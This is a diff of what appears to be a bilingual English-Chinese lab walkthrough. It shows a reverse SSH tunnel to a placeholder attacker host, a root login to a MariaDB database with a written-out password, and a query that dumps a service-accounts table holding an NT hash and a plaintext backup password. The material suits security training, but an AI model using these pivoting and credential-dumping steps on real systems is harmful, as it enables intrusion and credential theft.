@@ -131,8 +131,13 @@ ssh -R 1080 attacker@ATTACKER_IP
 
 **ZH.** RELAY 跑 MariaDB（`root` / `S3cretDB!2024`）。`service_accounts` 表現在把 CAIRN Fileshare 密碼存成 **NT hash**（非明文），backup 帳號密碼也改了：
 
+```bash
+# On RELAY. ~/duty_log.txt says where the index is and that this login opens it
+mariadb -u root -p'S3cretDB!2024' ledger
+```
+
 ```sql
-SELECT name, username, secret, host, note FROM service_accounts;
+SELECT service_name, username, password, host, notes FROM service_accounts;
 -- CAIRN Fileshare | sysadmin | 094a00b344f30bd97254e4626887f893 | cairn.internal | ... NT hash ...
 -- Gateway Maintenance SSH | backup | bkp_9Vq2-Lr7Tz | relay.internal | Used for automated backups
 ```
